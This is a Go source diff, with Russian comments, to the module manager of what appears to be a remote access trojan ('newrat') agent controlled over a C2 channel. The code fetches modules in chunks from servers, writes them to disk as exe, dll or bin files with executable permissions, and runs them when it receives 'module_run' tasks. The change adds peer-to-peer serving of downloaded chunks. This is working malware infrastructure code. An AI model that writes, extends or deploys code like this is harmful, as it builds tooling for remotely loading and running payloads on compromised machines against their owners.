@@ -32,15 +32,16 @@ import (
 
 // moduleInfo — что агент знает о модуле.
 type moduleInfo struct {
-	ID      string
-	Version string
-	Kind    string
-	Size    int64
-	Tree    string
-	Have    [][]byte // валидные чанки по индексу
-	Saved   bool     // целиком скачан и проверен
-	Serving bool
-	LastErr string
+	ID        string
+	Version   string
+	Kind      string
+	ChunkSize int
+	Size      int64
+	Tree      string
+	Have      [][]byte // валидные чанки по индексу
+	Saved     bool     // целиком скачан и проверен
+	Serving   bool
+	LastErr   string
 }
 
 type moduleMgr struct {
@@ -162,7 +163,7 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 	servers := append([]string{}, m.servers...)
 	m.mu.Unlock()
 	if md != nil && md.Saved {
-		return os.ReadFile(filepath.Join(dir, moduleID+".bin"))
+		return os.ReadFile(filepath.Join(dir, localName(moduleID, md.Kind)))
 	}
 
 	meta, err := client.ModuleMeta(moduleID)
@@ -181,7 +182,8 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 	if m.mods[moduleID] == nil {
 		m.mods[moduleID] = &moduleInfo{
 			ID: meta.Manifest.ModuleID, Version: meta.Manifest.Version, Kind: meta.Manifest.Kind,
-			Size: meta.Manifest.Size, Tree: meta.Manifest.TreeHash,
+			ChunkSize: meta.Manifest.ChunkSize,
+			Size:      meta.Manifest.Size, Tree: meta.Manifest.TreeHash,
 			Have: make([][]byte, meta.Manifest.Chunks),
 		}
 	}
@@ -253,6 +255,7 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 		return nil, errors.New(md.LastErr)
 	}
 	md.Saved, md.Serving = true, true
+	serveAdd(md.ID, filepath.Join(dir, localName(md.ID, md.Kind)), md.ChunkSize, md.Tree)
 	// сообщаем серверу, что держим все чанки
 	go func() {
 		idx := make([]int, meta.Manifest.Chunks)
@@ -265,9 +268,6 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 	}()
 	return buf.Bytes(), nil
 }
-
-// c2Base — собственный публичный адрес агента для сид-борда (из $NEWRAT_PUBLIC).
-func c2Base(_ *c2.Meta) string { return os.Getenv("NEWRAT_PUBLIC") }
 
 // fetch — задача cmd=module: {"module_id","url"?}; download — вернуть hex данных модуля.
 func (m *moduleMgr) fetch(client *c2.Client, agentID string, args json.RawMessage) (map[string]any, error) {
@@ -301,11 +301,14 @@ func writeLocal(dir, moduleID, kind string, data []byte) error {
 	if err := os.MkdirAll(dir, 0700); err != nil {
 		return err
 	}
-	name := moduleID + ".bin"
+	return os.WriteFile(filepath.Join(dir, localName(moduleID, kind)), data, 0700)
+}
+
+func localName(id, kind string) string {
 	if kind == "exe" || kind == "dll" {
-		name = moduleID + "." + kind
+		return id + "." + kind
 	}
-	return os.WriteFile(filepath.Join(dir, name), data, 0700)
+	return id + ".bin"
 }
 
 // act — cmd=module_run: скачать (если нет) и выполнить модуль.
